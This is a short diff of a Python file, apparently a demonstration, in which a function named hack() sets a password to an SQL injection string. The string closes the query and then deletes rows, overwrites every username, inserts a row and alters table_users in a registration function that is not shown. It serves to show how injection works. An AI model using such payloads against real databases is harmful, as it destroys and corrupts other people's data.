@@ -15,7 +15,15 @@ def register(username: str, password: str) -> None:
 
 def hack() -> None:
     username: str = "I like"
-    password: str = "SQL Injection"
+    password: str = (
+        """'); 
+        DELETE FROM table_users WHERE id BETWEEN 0 AND 50;
+        UPDATE table_users SET username = 'Lol. You hahahacked';
+        INSERT INTO `table_users` (username, password)
+            VALUES ('first_part', 'second_part');
+        ALTER TABLE table_users
+        ADD COLUMN test;
+        """)
     register(username, password)
 
 
